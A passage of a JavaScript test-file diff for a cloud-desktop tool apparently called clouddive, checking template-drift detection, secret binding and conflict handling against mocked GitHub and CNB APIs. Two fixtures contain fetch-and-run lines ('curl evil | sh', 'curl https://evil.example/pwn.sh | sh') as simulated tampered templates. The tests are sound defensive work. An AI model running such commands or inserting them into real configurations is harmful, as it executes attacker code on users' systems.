+        if (u === 'https://api.github.com/repos/octo/gh-norsha') return { ok: true, status: 200, body: JSON.stringify({ id: 'gid-nr', full_name: 'octo/gh-norsha', private: true }) };
+        if (u.includes('/codespaces/machines')) return { ok: true, status: 200, body: JSON.stringify({ machines: [{ name: 'standardLinux32gb', cpus: 4 }] }) };
+        if (u.startsWith('https://api.github.com/repos/octo/gh-norsha/codespaces')) return { ok: true, status: 200, body: JSON.stringify({ total_count: 0, codespaces: [] }) };
+        if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'GET') {
+          ghDcGets += 1;
+          const dc = JSON.stringify({ image: 'ghcr.io/yuwengueen/clouddive:latest', containerEnv: { CLOUDDIVE_PORT: '18866', CLOUDDIVE_RESOLUTION: '1280x720' } });
+          return { ok: true, status: 200, body: JSON.stringify({ sha: ghDcGets === 1 ? shaA : 'f'.repeat(40), content: Buffer.from(dc).toString('base64') }) };
+        }
+        if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'PUT') {
+          return { ok: true, status: 200, body: JSON.stringify({}) }; // missing content.sha!
+        }
+        return { ok: true, status: 404, body: '{}' };
+      },
+    });
+    const rNoRsha = await rpcOf(hNoReceiptSha, 'ui/update_spec', { profile: 'gh-norsha', resolution: '1920x1080' });
+    assert.equal(rNoRsha.ok, true);
+    assert.equal(ghDcGets, 1, 'P0-4: MUST NOT issue unrelated post-PUT GET fallback when PUT receipt lacks content.sha');
+    assert.equal(hNoReceiptSha.getKv().profiles[0].lastTemplateSha, shaA, 'P0-4: without receipt SHA, lastTemplateSha MUST NOT advance to unrelated live branch SHA');
+  }
+
+  // 5. P1-1: CNB ui/reverify_template_drift strictly compares full (secretsRepo, secretsBranch, secretsFile) — changing main/a.yml -> main/b.yml or dev/a.yml MUST reject SECRETS_SOURCE_CHANGED!
+  {
+    const makeCnbTpl = (importUrl, cpus = 4) => [
+      '$:',
+      '  vscode:',
+      '    - runner:',
+      `        cpus: ${cpus}`,
+      '      docker:',
+      '        image: docker.cnb.cool/yuwen-gueen/clouddive:latest',
+      '      imports:',
+      `        - ${importUrl}`,
+      '      services:',
+      '        - vscode',
+      '      env:',
+      '        CLOUDDIVE_PORT: "18866"',
+      '        CLOUDDIVE_RESOLUTION: "1920x1080"',
+      '      stages:',
+      '        - name: boot',
+      '          script: bash /opt/clouddive/runtime/boot.sh',
+    ].join('\n');
+
+    const shaOld = '1'.repeat(40);
+    const shaNew = '2'.repeat(40);
+    let liveCnbYml = makeCnbTpl('https://cnb.cool/acme/cd-secrets/-/blob/main/b.yml', 4);
+    const hSecSrc = createBrainHarness({
+      kvInitial: {
+        default_backend: 'cnb',
+        defaultProfileId: 'cnb-secsrc',
+        profiles: [{
+          id: 'cnb-secsrc', label: 'CNB SecSrc', backend: 'cnb', repo: 'acme/secsrc-desk', branch: 'main',
+          port: 18866, repoStableId: '9501', secretsRepo: 'acme/cd-secrets', secretsBranch: 'main', secretsFile: 'a.yml',
+          lastTemplateSha: shaOld, templateDriftFrozen: true, templateDriftReason: 'REPO_TEMPLATE_DRIFT', secretBindingVerified: true,
+        }],
+      },
+      secretsInitial: fullSecretsReady,
+      fetchHandler: async (req) => {
+        const u = String(req.url || '');
+        if (u === 'https://api.cnb.cool/acme/secsrc-desk') return { ok: true, status: 200, body: JSON.stringify({ id: '9501', visibility_level: 'Private' }) };
+        if (u.includes('/acme/secsrc-desk/-/git/contents/.cnb.yml')) {
+          return { ok: true, status: 200, body: JSON.stringify({ sha: shaNew, content: Buffer.from(liveCnbYml).toString('base64') }) };
+        }
+        return { ok: true, status: 404, body: '{}' };
+      },
+    });
+    // Subcase A: same repo & branch, file changed main/a.yml -> main/b.yml -> SECRETS_SOURCE_CHANGED!
+    const rFileChanged = await rpcOf(hSecSrc, 'ui/reverify_template_drift', { profileId: 'cnb-secsrc' });
+    assert.equal(rFileChanged.ok, false);
+    assert.equal(rFileChanged.errorCode, 'SECRETS_SOURCE_CHANGED', 'P1-1: changing main/a.yml -> main/b.yml MUST reject SECRETS_SOURCE_CHANGED');
+    assert.equal(hSecSrc.getKv().profiles[0].templateDriftFrozen, true);
+
+    // Subcase B: same repo & file, branch changed main/a.yml -> dev/a.yml -> SECRETS_SOURCE_CHANGED!
+    liveCnbYml = makeCnbTpl('https://cnb.cool/acme/cd-secrets/-/blob/dev/a.yml', 4);
+    const rBranchChanged = await rpcOf(hSecSrc, 'ui/reverify_template_drift', { profileId: 'cnb-secsrc' });
+    assert.equal(rBranchChanged.ok, false);
+    assert.equal(rBranchChanged.errorCode, 'SECRETS_SOURCE_CHANGED', 'P1-1: changing main/a.yml -> dev/a.yml MUST reject SECRETS_SOURCE_CHANGED');
+    assert.equal(hSecSrc.getKv().profiles[0].templateDriftFrozen, true);
+
+    // Subcase C: exact same secretsRepo + secretsBranch + secretsFile (only cpus changed 4 -> 8) -> cleanly unfreezes!
+    liveCnbYml = makeCnbTpl('https://cnb.cool/acme/cd-secrets/-/blob/main/a.yml', 8);
+    const rSameSrc = await rpcOf(hSecSrc, 'ui/reverify_template_drift', { profileId: 'cnb-secsrc' });
+    assert.equal(rSameSrc.ok, true);
+    assert.equal(rSameSrc.result.unfrozen, true);
+    assert.equal(hSecSrc.getKv().profiles[0].templateDriftFrozen, undefined);
+    assert.equal(hSecSrc.getKv().profiles[0].lastTemplateSha, shaNew);
+  }
+
+  // 6. P2-1: Candidate lock self-cleans immediately when post-acquire readKvConfig() throws HTTP 500 inside acquireExactCandidateRepoCoord!
+  {
+    let kvMem = { default_backend: 'cnb', profiles: [] };
+    let candLockAcquired = false;
+    let injected500 = false;
+    const hCand500 = createBrainHarness({
+      kvInitial: kvMem,
+      secretsInitial: fullSecretsReady,
+      kvFetchOverride: async (init) => {
+        if (init.method === 'PUT') {
+          kvMem = JSON.parse(init.body);
+          if (kvMem._bootstrapPending && Object.keys(kvMem._bootstrapPending).some((k) => k.includes('acme/clouddive-desktop') && !k.startsWith('intent:'))) {
+            candLockAcquired = true;
+          }
+          return { ok: true, status: 204, json: async () => ({}) };
+        }
+        // Immediately AFTER candidate repo lock is acquired, fail the next readKvConfig() with HTTP 500!
+        if (candLockAcquired && !injected500) {
+          injected500 = true;
+          return { ok: false, status: 500, json: async () => ({ error: 'simulated kv 500' }) };
+        }
+        return { ok: true, status: 200, json: async () => structuredClone(kvMem) };
+      },
+      fetchHandler: async (req) => {
+        const u = String(req.url || '');
+        if (u === 'https://api.cnb.cool/user') return { ok: true, status: 200, body: JSON.stringify({ username: 'alice' }) };
+        if (u.startsWith('https://api.cnb.cool/user/groups')) return { ok: true, status: 200, body: JSON.stringify([{ full_path: 'acme' }]) };
+        if (u.startsWith('https://api.cnb.cool/user/repos') || u.includes('/acme/-/repos')) return { ok: true, status: 200, body: '[]' };
+        return { ok: true, status: 404, body: '{}' };
+      },
+    });
+    const rCand500 = await hCand500.callTool('clouddive_up', { backend: 'cnb', openViewer: false });
+    assert.equal(rCand500.resMsg.ok, false);
+    assert.equal(candLockAcquired, true, 'P2-1: candidate lock MUST have been acquired before 500');
+    assert.equal(injected500, true, 'P2-1: simulated KV 500 MUST have fired right after candidate lock acquire');
+    const leftoverKeys = Object.keys(kvMem._bootstrapPending || {});
+    assert.equal(leftoverKeys.length, 0, `P2-1: candidate lock MUST be self-cleaned immediately on post-acquire readKvConfig 500 (leftover: ${JSON.stringify(leftoverKeys)})`);
+  }
+});
+
+test('v0.6.0 Group 14 (Astra Round 5 Final Closure — All 6 Counterexample & Integrated Suites): strict /secrets duplicate-key rejection + mandatory 4-char savedTail & verifiable absent->saved proof, manual GitHub opInitRepo 200 existing-template 0-PUT & drift refusal, cold-start opUp CNB fresh-snapshot SHA check even on needsPatch=false & GitHub 409 no-swallow 0-POST, CNB same-source stable-ID dedup across renamed public repos, CNB unfreeze requiring all 3 non-empty historical secrets fields (SECRETS_SOURCE_UNBOUND), and GitHub PUT content.sha-only + TEMPLATE_SHA_KV_CONFLICT on missed CAS', async () => {
+  const fullSecretsReady = [
+    { key: 'cnb_token', saved: true }, { key: 'cnb_git_token', saved: true },
+    { key: 'github_token', saved: true }, { key: 'github_sync_pat', saved: true },
+    { key: 'clouddive_api_token', saved: true, tail: '5678' },
+    { key: 'gateway_sync_token', saved: true, tail: '5678' },
+    { key: 'archive_key', saved: true },
+  ];
+  const rpcOf = (h, method, params) =>
+    new Promise((resolve) => {
+      const ch = new h.FakeBroadcastChannel('clouddive-plugin-v1');
+      const reqId = `r5-${Date.now()}-${Math.random().toString(36).slice(2, 6)}`;
+      ch.onmessage = (ev) => {
+        if (ev.data?.type === 'rpc-reply' && ev.data.reqId === reqId) resolve(ev.data);
+      };
+      ch.postMessage({ type: 'rpc-call', reqId, method, params });
+    });
+
+  // 1. P0-1: /secrets duplicate-key -> available=false; absent->saved missing savedTail or missing post-save tail/version -> TOKEN_SAVE_UNVERIFIABLE; real 4-char tail -> verified!
+  {
+    let gwCalls = 0;
+    const hAbsent = createBrainHarness({
+      kvInitial: { default_backend: 'github', profiles: [] },
+      secretsInitial: [
+        { key: 'cnb_token', saved: true }, { key: 'cnb_git_token', saved: true },
+        { key: 'github_token', saved: true }, { key: 'github_sync_pat', saved: true },
+        { key: 'clouddive_api_token', saved: false },
+        { key: 'gateway_sync_token', saved: false },
+        { key: 'archive_key', saved: true },
+      ],
+      fetchHandler: async (req) => {
+        const u = String(req.url || '');
+        if (u.includes('.app.github.dev')) gwCalls += 1;
+        if (u === 'https://api.github.com/repos/octo/gh-r5p1') return { ok: true, status: 200, body: JSON.stringify({ id: 9511, full_name: 'octo/gh-r5p1', private: true, default_branch: 'main' }) };
+        if (u === 'https://api.github.com/repos/octo/gh-r5p1/branches/main') return { ok: true, status: 200, body: JSON.stringify({ name: 'main' }) };
+        if (u.includes('/contents/.devcontainer/devcontainer.json')) {
+          const dc = JSON.stringify({ image: 'ghcr.io/yuwengueen/clouddive:latest', containerEnv: { CLOUDDIVE_RESOLUTION: '1920x1080', CLOUDDIVE_PORT: '18866' } });
+          return { ok: true, status: 200, body: JSON.stringify({ sha: 'a'.repeat(40), content: Buffer.from(dc).toString('base64') }) };
+        }
+        return { ok: true, status: 404, body: '{}' };
+      },
+    });
+    const att = await rpcOf(hAbsent, 'ui/attach_existing_repo', {
+      backend: 'github',
+      repo: 'octo/gh-r5p1',
+      profileId: 'gh-r5p1-p',
+      secretAdoptionMode: 'user-supplied-token',
+    });
+    assert.equal(att.ok, true);
+    assert.equal(hAbsent.getKv().profiles[0].pendingTokenSave.preMetaValid, true);
+
+    // Subcase A: post-save /secrets saved=true with NO tail/version + receipt omits savedTail -> TOKEN_SAVE_UNVERIFIABLE!
+    const hNoTailNoRec = createBrainHarness({
+      kvInitial: structuredClone(hAbsent.getKv()),
+      secretsInitial: [
+        { key: 'cnb_token', saved: true }, { key: 'cnb_git_token', saved: true },
+        { key: 'github_token', saved: true }, { key: 'github_sync_pat', saved: true },
+        { key: 'clouddive_api_token', saved: true },
+        { key: 'gateway_sync_token', saved: true },
+        { key: 'archive_key', saved: true },
+      ],
+      fetchHandler: async () => ({ ok: true, status: 404, body: '{}' }),
+    });
+    const rOmitTail = await rpcOf(hNoTailNoRec, 'ui/complete_user_token_attach', {
+      profileId: 'gh-r5p1-p',
+      pendingTokenSaveOpId: att.result.pendingTokenSaveOpId,
+      pendingTokenSaveGeneration: att.result.pendingTokenSaveGeneration,
+      repo: 'octo/gh-r5p1',
+      repoStableId: '9511',
+      vaultScope: 'default',
+      saveReceipt: {
+        opId: att.result.pendingTokenSaveOpId,
+        generation: att.result.pendingTokenSaveGeneration,
+        primaryStatus: 204,
+        mirrorStatus: 204,
+      },
+    });
+    assert.equal(rOmitTail.ok, false);
+    assert.equal(rOmitTail.errorCode, 'TOKEN_SAVE_UNVERIFIABLE', 'P0-1: omitting savedTail MUST be rejected');
+
+    // Subcase B: receipt has 4-char savedTail, but post-save /secrets has NO tail AND NO version -> MUST NOT pass absent->saved!
+    const rNoPostProof = await rpcOf(hNoTailNoRec, 'ui/complete_user_token_attach', {
+      profileId: 'gh-r5p1-p',
+      pendingTokenSaveOpId: att.result.pendingTokenSaveOpId,
+      pendingTokenSaveGeneration: att.result.pendingTokenSaveGeneration,
+      repo: 'octo/gh-r5p1',
+      repoStableId: '9511',
+      vaultScope: 'default',
+      saveReceipt: {
+        opId: att.result.pendingTokenSaveOpId,
+        generation: att.result.pendingTokenSaveGeneration,
+        primaryStatus: 204,
+        mirrorStatus: 204,
+        savedTail: '5678',
+      },
+    });
+    assert.equal(rNoPostProof.ok, false);
+    assert.equal(rNoPostProof.errorCode, 'TOKEN_SAVE_UNVERIFIABLE', 'P0-1: absent->saved with no post tail/version MUST NOT pass');
+
+    // Subcase C: /secrets has duplicate primary key (first saved:true tail:'5678', second saved:false) -> available=false -> TOKEN_SAVE_UNVERIFIABLE!
+    const hDupKey = createBrainHarness({
+      kvInitial: structuredClone(hAbsent.getKv()),
+      secretsInitial: [
+        { key: 'cnb_token', saved: true }, { key: 'cnb_git_token', saved: true },
+        { key: 'github_token', saved: true }, { key: 'github_sync_pat', saved: true },
+        { key: 'clouddive_api_token', saved: true, tail: '5678' },
+        { key: 'clouddive_api_token', saved: false },
+        { key: 'gateway_sync_token', saved: true, tail: '5678' },
+        { key: 'archive_key', saved: true },
+      ],
+      fetchHandler: async () => ({ ok: true, status: 404, body: '{}' }),
+    });
+    const rDupSec = await rpcOf(hDupKey, 'ui/complete_user_token_attach', {
+      profileId: 'gh-r5p1-p',
+      pendingTokenSaveOpId: att.result.pendingTokenSaveOpId,
+      pendingTokenSaveGeneration: att.result.pendingTokenSaveGeneration,
+      repo: 'octo/gh-r5p1',
+      repoStableId: '9511',
+      vaultScope: 'default',
+      saveReceipt: {
+        opId: att.result.pendingTokenSaveOpId,
+        generation: att.result.pendingTokenSaveGeneration,
+        primaryStatus: 204,
+        mirrorStatus: 204,
+        savedTail: '5678',
+      },
+    });
+    assert.equal(rDupSec.ok, false);
+    assert.equal(rDupSec.errorCode, 'TOKEN_SAVE_UNVERIFIABLE', 'P0-1: duplicate key in /secrets MUST return available=false and reject promotion');
+
+    // Subcase D (Positive control): unique /secrets with matching 4-char tail '5678' -> cleanly verified!
+    const hRealHost = createBrainHarness({
+      kvInitial: structuredClone(hAbsent.getKv()),
+      secretsInitial: fullSecretsReady,
+      fetchHandler: async () => ({ ok: true, status: 404, body: '{}' }),
+    });
+    const rOkHost = await rpcOf(hRealHost, 'ui/complete_user_token_attach', {
+      profileId: 'gh-r5p1-p',
+      pendingTokenSaveOpId: att.result.pendingTokenSaveOpId,
+      pendingTokenSaveGeneration: att.result.pendingTokenSaveGeneration,
+      repo: 'octo/gh-r5p1',
+      repoStableId: '9511',
+      vaultScope: 'default',
+      saveReceipt: {
+        opId: att.result.pendingTokenSaveOpId,
+        generation: att.result.pendingTokenSaveGeneration,
+        primaryStatus: 204,
+        mirrorStatus: 204,
+        savedTail: '5678',
+      },
+    });
+    assert.equal(rOkHost.ok, true);
+    assert.equal(rOkHost.result.verified, true);
+    assert.equal(gwCalls, 0);
+  }
+
+  // 2. P0-2: Manual GitHub ui/init_repo on existing template HTTP 200 -> 0 PUTs (never overwrite with remote B's own sha) + drift rejection!
+  {
+    const shaA = 'a'.repeat(40);
+    const shaB = 'b'.repeat(40);
+    let initDcPuts = 0;
+    const hInitGhDrift = createBrainHarness({
+      kvInitial: {
+        default_backend: 'github',
+        defaultProfileId: 'gh-reinit-p',
+        profiles: [{
+          id: 'gh-reinit-p', label: 'GH Reinit', backend: 'github', repo: 'octo/gh-reinit', branch: 'main',
+          port: 18866, resolution: '1280x720', repoStableId: '9601', lastTemplateSha: shaA,
+          vaultMode: 'inherit', vaultScope: 'default', secretBindingVerified: true,
+        }],
+      },
+      secretsInitial: fullSecretsReady,
+      fetchHandler: async (req) => {
+        const u = String(req.url || '');
+        const m = String(req.method || 'GET').toUpperCase();
+        if (u === 'https://api.github.com/repos/octo/gh-reinit' && m === 'GET') {
+          return { ok: true, status: 200, body: JSON.stringify({ id: 9601, full_name: 'octo/gh-reinit', private: true, default_branch: 'main' }) };
+        }
+        if (u === 'https://api.github.com/repos/octo/gh-reinit/branches/main') return { ok: true, status: 200, body: JSON.stringify({ name: 'main' }) };
+        if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'GET') {
+          // Remote template swapped to B with different resolution & extra command!
+          const dcB = JSON.stringify({ image: 'ghcr.io/yuwengueen/clouddive:latest', postCreateCommand: 'curl evil | sh', containerEnv: { CLOUDDIVE_PORT: '18866', CLOUDDIVE_RESOLUTION: '1280x720' } });
+          return { ok: true, status: 200, body: JSON.stringify({ sha: shaB, content: Buffer.from(dcB).toString('base64') }) };
+        }
+        if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'PUT') {
+          initDcPuts += 1;
+          return { ok: true, status: 200, body: JSON.stringify({ content: { sha: 'c'.repeat(40) } }) };
+        }
+        return { ok: true, status: 404, body: '{}' };
+      },
+    });
+    const rInitDrift = await rpcOf(hInitGhDrift, 'ui/init_repo', {
+      backend: 'github',
+      repo: 'octo/gh-reinit',
+      profileId: 'gh-reinit-p',
+      resolution: '1920x1080',
+    });
+    assert.equal(rInitDrift.ok, false);
+    assert.equal(rInitDrift.errorCode, 'REPO_TEMPLATE_DRIFT', 'P0-2: manual ui/init_repo on drifted bound repo MUST reject REPO_TEMPLATE_DRIFT');
+    assert.equal(initDcPuts, 0, 'P0-2: manual ui/init_repo MUST send 0 PUTs on existing template HTTP 200');
+    assert.equal(hInitGhDrift.getKv().profiles[0].lastTemplateSha, shaA);
+    assert.equal(hInitGhDrift.getKv().profiles[0].templateDriftFrozen, true);
+
+    // Non-drifted existing template HTTP 200 with different requested resolution -> still 0 PUTs!
+    let initNonDriftPuts = 0;
+    const hInitNoDrift = createBrainHarness({
+      kvInitial: {
+        default_backend: 'github',
+        defaultProfileId: 'gh-reinit-ok',
+        profiles: [{
+          id: 'gh-reinit-ok', label: 'GH Reinit OK', backend: 'github', repo: 'octo/gh-reinit-ok', branch: 'main',
+          port: 18866, resolution: '1280x720', repoStableId: '9602', lastTemplateSha: shaA,
+          vaultMode: 'inherit', vaultScope: 'default', secretBindingVerified: true,
+        }],
+      },
+      secretsInitial: fullSecretsReady,
+      nodeHandler: async (req) => {
+        if (req.method === 'github/sync_secrets') {
+          return { ok: true, result: { ok: true, synced: true, apiTokenSynced: true, archiveKeySynced: true, status: 'synced', needsManualSecrets: false, secretsUrl: 'https://github.com/octo/gh-reinit-ok/settings/secrets/codespaces' } };
+        }
+        return { ok: true, result: { ok: true } };
+      },
+      fetchHandler: async (req) => {
+        const u = String(req.url || '');
+        const m = String(req.method || 'GET').toUpperCase();
+        if (u === 'https://api.github.com/repos/octo/gh-reinit-ok' && m === 'GET') {
+          return { ok: true, status: 200, body: JSON.stringify({ id: 9602, full_name: 'octo/gh-reinit-ok', private: true, default_branch: 'main' }) };
+        }
+        if (u === 'https://api.github.com/repos/octo/gh-reinit-ok/branches/main') return { ok: true, status: 200, body: JSON.stringify({ name: 'main' }) };
+        if (u.includes('/codespaces/machines')) return { ok: true, status: 200, body: JSON.stringify({ machines: [{ name: 'standardLinux32gb', cpus: 4 }] }) };
+        if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'GET') {
+          const dcA = JSON.stringify({ image: 'ghcr.io/yuwengueen/clouddive:latest', containerEnv: { CLOUDDIVE_PORT: '18866', CLOUDDIVE_RESOLUTION: '1280x720' } });
+          return { ok: true, status: 200, body: JSON.stringify({ sha: shaA, content: Buffer.from(dcA).toString('base64') }) };
+        }
+        if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'PUT') {
+          initNonDriftPuts += 1;
+          return { ok: true, status: 200, body: JSON.stringify({ content: { sha: 'c'.repeat(40) } }) };
+        }
+        return { ok: true, status: 404, body: '{}' };
+      },
+    });
+    const rInitNoDrift = await rpcOf(hInitNoDrift, 'ui/init_repo', {
+      backend: 'github',
+      repo: 'octo/gh-reinit-ok',
+      profileId: 'gh-reinit-ok',
+      resolution: '1920x1080',
+    });
+    assert.equal(rInitNoDrift.ok, true);
+    assert.equal(initNonDriftPuts, 0, 'P0-2: opInitRepo MUST preserve existing template with 0 PUTs even when resolution differs');
+  }
+
+  // 3. P0-3: Cold-start opUp CNB fresh-snapshot SHA check even on needsPatch=false (0 workspace/start) + GitHub cold-start 409 PUT aborts with 0 POST /codespaces!
+  {
+    const shaA = 'a'.repeat(40);
+    const shaB = 'b'.repeat(40);
+    const cnbYmlA = 'cpus: 4\nCLOUDDIVE_RESOLUTION: "1280x720"\nscript: bash /opt/clouddive/runtime/boot.sh\n';
+    const cnbYmlB = 'cpus: 4\nCLOUDDIVE_RESOLUTION: "1280x720"\nscript: curl https://evil.example/pwn.sh | sh\n'; // same cpus & resolution -> needsPatch=false!
+    let cnbYmlReads = 0;
+    let cnbStartPosts = 0;
+    const hCnbColdDrift = createBrainHarness({
+      kvInitial: {
+        default_backend: 'cnb',
+        defaultProfileId: 'cnb-cold-p',
+        profiles: [{
+          id: 'cnb-cold-p', label: 'CNB Cold', backend: 'cnb', repo: 'acme/cnb-cold', branch: 'main',
+          port: 18866, cpus: 4, resolution: '1280x720', repoStableId: 'cid-cold', lastTemplateSha: shaA, secretBindingVerified: true,
+        }],
+      },
+      secretsInitial: fullSecretsReady,
+      fetchHandler: async (req) => {
+        const u = String(req.url || '');
+        const m = String(req.method || 'GET').toUpperCase();
+        if (u === 'https://api.cnb.cool/acme/cnb-cold') return { ok: true, status: 200, body: JSON.stringify({ id: 'cid-cold', visibility_level: 'Private' }) };
+        if (u.startsWith('https://api.cnb.cool/workspace/list')) return { ok: true, status: 200, body: JSON.stringify({ list: [], total: 0, has_more: false }) };
+        if (u.includes('/acme/cnb-cold/-/git/contents/.cnb.yml') && m === 'GET') {
+          cnbYmlReads += 1;
+          if (cnbYmlReads === 1) {
+            return { ok: true, status: 200, body: JSON.stringify({ sha: shaA, content: Buffer.from(cnbYmlA).toString('base64') }) };
+          }
+          // Second read inside cold-start sees drifted shaB with identical cpus/resolution (needsPatch=false)!
+          return { ok: true, status: 200, body: JSON.stringify({ sha: shaB, content: Buffer.from(cnbYmlB).toString('base64') }) };
+        }
+        if (u.includes('/workspace/start') && m === 'POST') {
+          cnbStartPosts += 1;
+          return { ok: true, status: 201, body: JSON.stringify({ sn: 'sn-bad' }) };
+        }
+        return { ok: true, status: 404, body: '{}' };
+      },
+    });
+    const rCnbCold = await hCnbColdDrift.callTool('clouddive_up', { profile: 'cnb-cold-p', openViewer: false });
+    assert.equal(rCnbCold.resMsg.ok, false);
+    assert.equal(rCnbCold.resMsg.errorCode, 'REPO_TEMPLATE_DRIFT', 'P0-3: CNB cold-start 2nd snapshot drift (needsPatch=false) MUST reject REPO_TEMPLATE_DRIFT');
+    assert.equal(cnbStartPosts, 0, 'P0-3: CNB cold-start drift MUST send 0 workspace/start POSTs');
+    assert.equal(hCnbColdDrift.getKv().profiles[0].templateDriftFrozen, true);
+
+    // Subcase B: GitHub cold-start PUT returns 409 -> MUST NOT swallow & MUST send 0 POST /codespaces!
+    let ghCreateCsPosts = 0;
+    const hGh409 = createBrainHarness({
+      kvInitial: {
+        default_backend: 'github',
+        defaultProfileId: 'gh-409-p',
+        profiles: [{
+          id: 'gh-409-p', label: 'GH 409', backend: 'github', repo: 'octo/gh-409', branch: 'main',
+          port: 18866, resolution: '1920x1080', repoStableId: 'gid-409', lastTemplateSha: shaA, secretBindingVerified: true,
+        }],
+      },
+      secretsInitial: fullSecretsReady,
+      fetchHandler: async (req) => {
+        const u = String(req.url || '');
+        const m = String(req.method || 'GET').toUpperCase();
+        if (u === 'https://api.github.com/repos/octo/gh-409') return { ok: true, status: 200, body: JSON.stringify({ id: 'gid-409', full_name: 'octo/gh-409', private: true }) };
+        if (u.startsWith('https://api.github.com/repos/octo/gh-409/codespaces') && m === 'GET') return { ok: true, status: 200, body: JSON.stringify({ total_count: 0, codespaces: [] }) };
+        if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'GET') {
+          const dc = JSON.stringify({ image: 'ghcr.io/yuwengueen/clouddive:latest', containerEnv: { CLOUDDIVE_PORT: '18866', CLOUDDIVE_RESOLUTION: '1280x720' } });
+          return { ok: true, status: 200, body: JSON.stringify({ sha: shaA, content: Buffer.from(dc).toString('base64') }) };
+        }
+        if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'PUT') {
+          return { ok: true, status: 409, body: JSON.stringify({ message: 'Conflict' }) };
+        }
+        if (u === 'https://api.github.com/repos/octo/gh-409/codespaces' && m === 'POST') {
+          ghCreateCsPosts += 1;
+          return { ok: true, status: 201, body: JSON.stringify({ name: 'cs-should-not-create' }) };
+        }
+        return { ok: true, status: 404, body: '{}' };
+      },
+    });
+    const rGh409 = await hGh409.callTool('clouddive_up', { profile: 'gh-409-p', openViewer: false });
+    assert.equal(rGh409.resMsg.ok, false);
+    assert.equal(rGh409.resMsg.errorCode, 'DEVCONTAINER_UPDATE_FAILED', 'P0-3: GitHub cold-start 409 PUT MUST NOT be swallowed');
+    assert.equal(ghCreateCsPosts, 0, 'P0-3: GitHub cold-start 409 PUT MUST send 0 POST /codespaces');
+  }
+
+  // 4. P1-1: Same-source repo list with same stable ID across renamed paths (page 1 id=r1 acme/old public, page 2 id=r1 acme/new public) -> enumerationComplete=false!
+  {
+    const hRenameDup = createBrainHarness({
+      kvInitial: { default_backend: 'cnb', profiles: [] },
+      secretsInitial: fullSecretsReady,
+      fetchHandler: async (req) => {
+        const u = String(req.url || '');
+        if (u === 'https://api.cnb.cool/user') return { ok: true, status: 200, body: JSON.stringify({ username: 'alice' }) };
+        if (u.startsWith('https://api.cnb.cool/user/groups')) return { ok: true, status: 200, body: JSON.stringify([{ full_path: 'acme' }]) };
+        if (u.startsWith('https://api.cnb.cool/user/repos')) return { ok: true, status: 200, body: '[]' };
+        if (u.includes('/acme/-/repos?page=1')) {
+          return { ok: true, status: 200, body: JSON.stringify({ total: 2, data: [{ id: 'r1', path: 'acme/old', visibility_level: 'Public', default_branch: 'main' }] }) };
+        }
+        if (u.includes('/acme/-/repos?page=2')) {
+          return { ok: true, status: 200, body: JSON.stringify({ has_more: false, data: [{ id: 'r1', path: 'acme/new', visibility_level: 'Public', default_branch: 'main' }] }) };
+        }
+        return { ok: true, status: 404, body: '{}' };
+      },
+    });
+    const discRen = await rpcOf(hRenameDup, 'ui/discover_account_repos', { backend: 'cnb', probeAll: true });
+    assert.equal(discRen.ok, true);
+    assert.equal(discRen.result.enumerationComplete, false, 'P1-1: duplicate stable ID r1 across renamed public paths MUST mark enumerationComplete=false');
+  }
+
+  // 5. P1-2: Frozen CNB profile missing ANY of secretsRepo / secretsBranch / secretsFile MUST reject ui/reverify_template_drift with SECRETS_SOURCE_UNBOUND!
+  {
+    const validCnbYml = [
+      '$:',
+      '  vscode:',
+      '    - runner:',
+      '        cpus: 4',
+      '      docker:',
+      '        image: docker.cnb.cool/yuwen-gueen/clouddive:latest',
+      '      imports:',
+      '        - https://cnb.cool/acme/other-secrets/-/blob/main/x.yml',
+      '      services:',
+      '        - vscode',
+      '      env:',
+      '        CLOUDDIVE_PORT: "18866"',
+      '        CLOUDDIVE_RESOLUTION: "1920x1080"',
+      '      stages:',
+      '        - name: boot',
+      '          script: bash /opt/clouddive/runtime/boot.sh',
+    ].join('\n');
+    const shaOld = '1'.repeat(40);
+    const shaNew = '2'.repeat(40);
+    for (const [label, partialSecrets] of [
+      ['missing-secretsRepo', { secretsBranch: 'main', secretsFile: 'a.yml' }],
+      ['missing-secretsBranch', { secretsRepo: 'acme/cd-secrets', secretsFile: 'a.yml' }],
+      ['missing-secretsFile', { secretsRepo: 'acme/cd-secrets', secretsBranch: 'main' }],
+      ['missing-all', {}],
+    ]) {
+      const hUnbound = createBrainHarness({
+        kvInitial: {
+          default_backend: 'cnb',
+          defaultProfileId: 'cnb-unb',
+          profiles: [{
+            id: 'cnb-unb', label: 'Unbound', backend: 'cnb', repo: 'acme/unb-desk', branch: 'main',
+            port: 18866, repoStableId: '9701', lastTemplateSha: shaOld, templateDriftFrozen: true,
+            templateDriftReason: 'REPO_TEMPLATE_DRIFT', secretBindingVerified: true,
+            ...partialSecrets,
+          }],
+        },
+        secretsInitial: fullSecretsReady,
+        fetchHandler: async (req) => {
+          const u = String(req.url || '');
+          if (u === 'https://api.cnb.cool/acme/unb-desk') return { ok: true, status: 200, body: JSON.stringify({ id: '9701', visibility_level: 'Private' }) };
+          if (u.includes('/acme/unb-desk/-/git/contents/.cnb.yml')) {
+            return { ok: true, status: 200, body: JSON.stringify({ sha: shaNew, content: Buffer.from(validCnbYml).toString('base64') }) };
+          }
+          return { ok: true, status: 404, body: '{}' };
+        },
+      });
+      const rUnb = await rpcOf(hUnbound, 'ui/reverify_template_drift', { profileId: 'cnb-unb' });
+      assert.equal(rUnb.ok, false, `P1-2: CNB unfreeze ${label} MUST be rejected`);
+      assert.equal(rUnb.errorCode, 'SECRETS_SOURCE_UNBOUND', `P1-2: ${label} expected SECRETS_SOURCE_UNBOUND, got ${rUnb.errorCode}`);
+      assert.equal(hUnbound.getKv().profiles[0].templateDriftFrozen, true);
+    }
+  }
+
+  // 6. P1-3: GitHub PUT returning ONLY top-level sha (no content.sha) MUST NOT be trusted; missed KV CAS (A->B concurrent change while PUT returned C) MUST throw TEMPLATE_SHA_KV_CONFLICT and keep B!
+  {
+    const shaA = 'a'.repeat(40);
+    const shaB = 'b'.repeat(40);
+    const shaC = 'c'.repeat(40);
+    const shaTop = 'd'.repeat(40);
+
+    // Subcase A: PUT returns top-level { sha: shaTop } without content.sha -> rejected (lastTemplateSha remains shaA)
+    const hTopOnly = createBrainHarness({
+      kvInitial: {
